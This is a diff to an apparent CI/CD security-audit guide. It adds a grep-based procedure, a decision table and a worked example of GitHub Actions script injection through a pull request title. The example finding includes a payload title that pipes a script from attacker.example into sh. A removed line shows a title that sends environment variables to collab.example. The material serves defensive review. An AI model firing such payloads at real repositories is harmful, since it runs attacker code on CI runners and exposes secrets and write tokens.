@@ -15,6 +15,160 @@ Any repo with `.github/workflows/`, `.gitlab-ci.yml`, `.circleci/config.yml`, `J
 `requirements*.txt`, `package.json` scripts, `renovate.json` or `.github/dependabot.yml`. Open-source repos
 accepting outside PRs are the highest-risk case.
 
+## Procedure (do these in order)
+
+Work through every step for every pipeline file. Write each hit into your work list as `file:line`,
+and close each one as `found`, `clean` or `inconclusive` before you finish.
+
+1. **List the pipeline files.** Run:
+
+   ```bash
+   ls .github/workflows/ .gitlab-ci.yml .circleci/config.yml Jenkinsfile azure-pipelines.yml bitbucket-pipelines.yml 2>/dev/null
+   find . -name "Dockerfile*" -o -name "*.gitlab-ci.yml" -o -name "action.yml" -o -name "renovate.json" -o -name "dependabot.yml" | grep -v node_modules
+   ```
+
+2. **Mark the triggers that outsiders can fire.** Run:
+
+   ```bash
+   grep -nE "pull_request_target|workflow_run|issue_comment|issues:|discussion|pull_request_review|workflow_dispatch|repository_dispatch" .github/workflows/*
+   ```
+
+   Write for each workflow: trigger, and `outsider: yes` when it is `pull_request_target`,
+   `workflow_run`, `issue_comment`, `issues`, `discussion` or a fork merge-request pipeline.
+3. **Find untrusted expressions.** Run:
+
+   ```bash
+   grep -nE '[$][{][{] *(github\.event\.|github\.head_ref|inputs\.|steps\.[a-z0-9_-]+\.outputs\.)' .github/workflows/*
+   ```
+
+   For each hit, read which key the line is under. Under `run:` or a `script:` block: the value is
+   pasted into code. Under `env:` or `with:` of a trusted action: it is passed as data.
+4. **Find checkouts of pull request code.** Run
+   `grep -nE "ref: *[$][{][{] *github\.(event\.pull_request\.head|head_ref)|refs/pull/" .github/workflows/*`.
+   In an `outsider: yes` workflow, read every step after that checkout: `npm install`, `make`, tests
+   and build scripts all execute the pull request's code.
+5. **Read permissions and secrets.** Run `grep -nE "permissions:|secrets\.|id-token" .github/workflows/*`.
+   Write for each job: token scopes (no `permissions:` block means the repository default, which may
+   be write) and which secrets it reads.
+6. **Find unpinned actions and images.** Run:
+
+   ```bash
+   grep -nE "uses: *[^./ ][^@ ]*@" .github/workflows/* | grep -vE "@[0-9a-f]{40}"
+   grep -rnE "^FROM +[^ ]+(:latest)?( |$)" --include="Dockerfile*" . | grep -v "@sha256:"
+   ```
+
+   Note first-party (`actions/*`, `github/*`) apart from third-party, and whether the job holds secrets.
+7. **Find download-and-run and unlocked installs.** Run:
+
+   ```bash
+   grep -rnE "(curl|wget)[^|]*\| *(sudo +)?(ba)?sh|npm install( |$)|pip install [^-]|--extra-index-url|go install [^ ]+@latest" .github .gitlab-ci.yml Jenkinsfile Dockerfile* Makefile scripts 2>/dev/null
+   ```
+
+   Check that a lockfile is committed and that CI uses the locked form (`npm ci`,
+   `--frozen-lockfile`, `pip install --require-hashes`).
+8. **Runners, caches and artifacts (second order).** Run
+   `grep -nE "runs-on: *\[?self-hosted|actions/cache|upload-artifact|download-artifact" .github/workflows/*`.
+   An `outsider: yes` job on a self-hosted runner is a candidate. A cache or artifact written by an
+   untrusted job and read by a privileged job (`workflow_run`) carries the untrusted content across.
+9. **Release and publish.** For jobs that publish or deploy, check for a protected environment with
+   reviewers and for provenance or signing. A publish job that any push or any outsider trigger
+   reaches is a candidate.
+10. **Siblings and variants.** The same step is usually copied. Grep the expression or the action name
+    across all workflows, composite actions (`action.yml`), reusable workflows and `actions/github-script`
+    bodies. Then check the sibling pipelines (release, nightly, docs, bot and labeler workflows, which
+    are often over-permissioned), the other CI systems and local scripts the repository uses (Makefile,
+    `scripts/`, pre-commit, `tox`), and every Dockerfile and compose file. Log each file.
+
+## Finding or not (decision table)
+
+Take the first row that matches.
+
+| What the file shows | Outcome |
+|---|---|
+| An untrusted expression (`github.event.*` text fields, `github.head_ref`, an `inputs.*` an outsider sets) inside `run:` or `script:` in an `outsider: yes` workflow | `candidate`, confidence 80+ |
+| An `outsider: yes` workflow checks out the pull request ref and then runs anything from it (install, build, test) | `candidate`, confidence 80+ |
+| The same expression inside `run:` in a workflow that only collaborators can trigger | `candidate`, confidence 50 to 79, severity one band lower |
+| `outsider: yes` job on a self-hosted runner | `candidate`, confidence 80+ |
+| A privileged workflow reads an artifact or cache that an untrusted job wrote, and uses it as code or as a path | `candidate`, confidence 50 to 79 |
+| A third-party action referenced by tag or branch in a job that holds secrets or a write token | `candidate`, confidence 80+, severity medium |
+| Download-and-run (`curl` or `wget` piped to a shell), an install without a lockfile, or an extra package index, in a job that holds secrets or builds a release | `candidate`, confidence 50 to 79 |
+| No `permissions:` block, or write scopes the job does not use | `candidate`, confidence 50 to 79, severity low or medium |
+| The expression is not attacker-controlled (`github.sha`, `github.run_id`, `github.repository`, `github.event.number`) or is passed through `env:` and used as a quoted variable | `clean`; name the line |
+| `pull_request_target` that only labels or comments, checks out nothing from the pull request and has no untrusted expression in `run:` | `clean` |
+| `pull_request` from forks (read-only token, no secrets by default) | `clean` for injection impact; still log unpinned actions |
+| Actions pinned to a full commit SHA; lockfile with `npm ci` or equivalent | `clean` |
+| Otherwise | `inconclusive: <what you could not read, for example organization settings>` |
+
+## Worked example
+
+`.github/workflows/greet.yml`, lines 1 to 14. It never checks out the pull request, so a check for
+"pull_request_target plus checkout" calls it safe.
+
+```yaml
+ 1  name: greet
+ 2  on:
+ 3    pull_request_target:
+ 4      types: [opened, edited]
+ 5  permissions:
+ 6    contents: read
+ 7    pull-requests: write
+ 8  jobs:
+ 9    greet:
+10      runs-on: ubuntu-latest
+11      steps:
+12        - name: Check title
+13          run: |
+14            echo "Checking ${{ github.event.pull_request.title }}"
+```
+
+Step 2: trigger `pull_request_target`, `outsider: yes`. Step 3: line 14 is under `run:`.
+Step 5: token has `pull-requests: write` (line 7); no secrets read.
+
+| Hop | Where | What happens to the value |
+|---|---|---|
+| 1 | greet.yml:3 | any fork's pull request starts the workflow in the base repository's context |
+| 2 | greet.yml:14 | the title is pasted into the script text before the shell runs |
+| 3 | greet.yml:7 | commands run with a token that can write to pull requests |
+
+Decision table: row 1, `candidate`, confidence 80+. An outsider runs commands with a write token and
+no secrets are read: severity `high`. The finding line:
+
+```json
+{"id": "SH-CI-CD-001", "class": "ci-cd", "title": "Script injection in pull_request_target workflow: PR title expanded inside run", "severity": "high", "cwe": ["CWE-77"], "owasp": ["A08:2021-Software and Data Integrity Failures"], "file": ".github/workflows/greet.yml", "line": 14, "source": ".github/workflows/greet.yml:14 github.event.pull_request.title - set by anyone who opens a pull request, forks included", "sink": ".github/workflows/greet.yml:13 run: step - the expression is pasted into the shell script before the shell runs", "data_flow": [{"file": ".github/workflows/greet.yml", "line": 3, "note": "trigger pull_request_target: runs for pull requests from forks, in the base repository's context"}, {"file": ".github/workflows/greet.yml", "line": 7, "note": "the job token has pull-requests: write"}, {"file": ".github/workflows/greet.yml", "line": 14, "note": "PR title expanded inside the run script: a quote in the title ends the string and adds commands"}], "why_it_matters": "Anyone can open a pull request whose title runs commands on the runner with a token that can write to pull requests, and with any secret the job is later given.", "payload": "PR title: a\"; curl -s https://attacker.example/x | sh; echo \"", "mitigation": "Pass the title through an environment variable and use it quoted: env: TITLE: ${{ github.event.pull_request.title }} and run: echo \"Checking $TITLE\". Use the pull_request trigger where write access is not needed.", "evidence": ".github/workflows/greet.yml:14\necho \"Checking ${{ github.event.pull_request.title }}\"\n.github/workflows/greet.yml:3\npull_request_target:\nNot checked: organization-level secrets available to this repository's workflows.", "confidence": 90, "status": "candidate"}
+```
+
+The safe near-twin uses the same trigger and the same field. The value arrives as data:
+
+```yaml
+12        - name: Check title
+13          env:
+14            TITLE: ${{ github.event.pull_request.title }}
+15          run: |
+16            echo "Checking $TITLE"
+```
+
+```
+## [ci-cd] .github/workflows/greet.yml - 2026-01-15T13:00:00Z
+- technique: listed triggers; grep of untrusted expressions; read the key each one sits under
+- scope: .github/workflows/greet.yml (all jobs)
+- result: clean
+- notes: pull_request_target, but the title is passed through env (:14) and used as a quoted shell variable (:16); no checkout of the pull request; permissions limited to pull-requests: write (:7)
+```
+
+## Severity for this class
+
+| What an attacker reaches | Severity |
+|---|---|
+| An outsider reaches repository or organization secrets, a token with `contents: write`, or a release or publish step, with no approval | critical |
+| An outsider runs commands with a limited write token, or on a self-hosted runner | high |
+| The same paths, but only for collaborators with write access | medium |
+| Third-party action by tag, download-and-run, or unlocked install in a job with secrets | medium |
+| Over-broad permissions with no untrusted input, missing pinning in jobs without secrets, other hygiene | low |
+
+Each row already says who can reach it. The table follows `<plugin_root>/references/severity-rubric.md`
+section 1, which wins where they differ. This is the hunter's first severity; the verifier sets the
+final one from CVSS.
+
 ## Sources
 Attacker-influenced fields: PR title, body, branch and head ref names, commit messages, author names, issue and
 comment bodies, labels, release names, `workflow_dispatch` inputs, file contents of a fork's checkout, build
@@ -67,24 +221,7 @@ artifacts from untrusted runs, cache contents, package names and versions from r
   `evaluate`, scripts approved without review; GitLab variables unprotected and exposed to merge request
   pipelines from forks, `CI_MERGE_REQUEST_TITLE` or `CI_COMMIT_MESSAGE` in `script:` lines.
 
-## Detection recipe
-1. List every pipeline file and its triggers. Mark triggers that run for outsiders (`pull_request_target`,
-   `workflow_run`, `issue_comment`, `issues`, forks, merge request pipelines from forks).
-2. For each privileged workflow, answer three questions: what secrets and token scopes exist, what untrusted
-   data enters (event fields, checked-out files, artifacts), and what executes it.
-3. `rg '\$\{\{\s*(github\.event\.|github\.head_ref|inputs\.)' .github/workflows` and check each hit sits in
-   `env:` rather than `run:` or `script:`.
-4. `rg -P 'uses:\s*[^./][^@]*@(?![0-9a-f]{40})' .github/workflows` for unpinned actions; note first-party
-   (`actions/*`) vs third-party and which jobs hold secrets.
-5. Read `permissions:` at workflow and job level; find jobs that write but only need read.
-6. Check every checkout in a privileged trigger for a PR ref, then follow what runs afterwards.
-7. Review install and build steps for lockfile use, integrity checks, registries, and download-and-execute.
-8. Inspect Dockerfiles and release scripts; check publish jobs for environment protection and provenance.
-9. Check dependency update config: automerge of major updates, no cooldown, unreviewed bot PRs.
-
 ## PoC templates (illustrative, for authorized review)
-- Script injection: open an issue or PR titled `a"; curl https://collab.example/$(printenv | base64 -w0) #`
-  and show the workflow `run:` line that interpolates the title.
 - Pwn request: fork, add a modified `package.json` `postinstall` or `Makefile` target, open a PR, and show a
   `pull_request_target` job checking out the head ref and running install or build with secrets in scope.
 - Unpinned action: show the mutable tag and that a compromise or retag of that action runs in a job with
@@ -92,14 +229,6 @@ artifacts from untrusted runs, cache contents, package names and versions from r
 - Dependency confusion: show an internal package name absent from the public registry and an install path that
   consults it; do not publish anything.
 - Artifact trust: show `workflow_run` downloading a fork artifact and executing or publishing it.
-
-## Variant hunting
-- Once one injectable expression is found, grep all workflows, composite actions (`action.yml`) and reusable
-  workflows for the same context fields; check `actions/github-script` JavaScript bodies as well as `run:`.
-- Sibling pipelines: release vs test, nightly, docs, bot or labeler workflows (often over-permissioned).
-- Other CI systems and local scripts the repo also uses (Makefile, `scripts/`, pre-commit, `tox`).
-- Every Dockerfile and compose file, not just the main one; base image tags across all of them.
-- Third-party actions that themselves fetch and run code at runtime.
 
 ## False-positive filters
 - The expression is not attacker-controlled (e.g. `github.sha`, `github.run_id`, `github.repository`, secrets
@@ -113,14 +242,12 @@ artifacts from untrusted runs, cache contents, package names and versions from r
 - Workflow is gated by a protected environment with required reviewers, and the untrusted code runs earlier
   without secrets. Test and example directories rarely matter.
 
-## CWE / OWASP / severity
+## CWE / OWASP
 CWE-829 (inclusion of functionality from untrusted control sphere), CWE-494 (download of code without
 integrity check), CWE-1395 (dependency on vulnerable third-party component), CWE-77 for script injection,
 CWE-532 or CWE-200 for secrets in logs. OWASP A08:2021 Software and Data Integrity Failures; OWASP Top 10
 CI/CD Security Risks (Poisoned Pipeline Execution, Dependency Chain Abuse, Insufficient Credential Hygiene).
-Severity: **critical** when an outsider reaches secrets or release publishing with no approval; **high** for
-exploitable script injection or write tokens in untrusted contexts; **medium** for unpinned actions in secret-
-holding jobs and unverified downloads; **low** for hygiene gaps without a path.
+Severity: use the table in "Severity for this class" above.
 
 ## Chaining hints
 Workflow injection -> repo write token -> push to default branch or release -> downstream compromise;
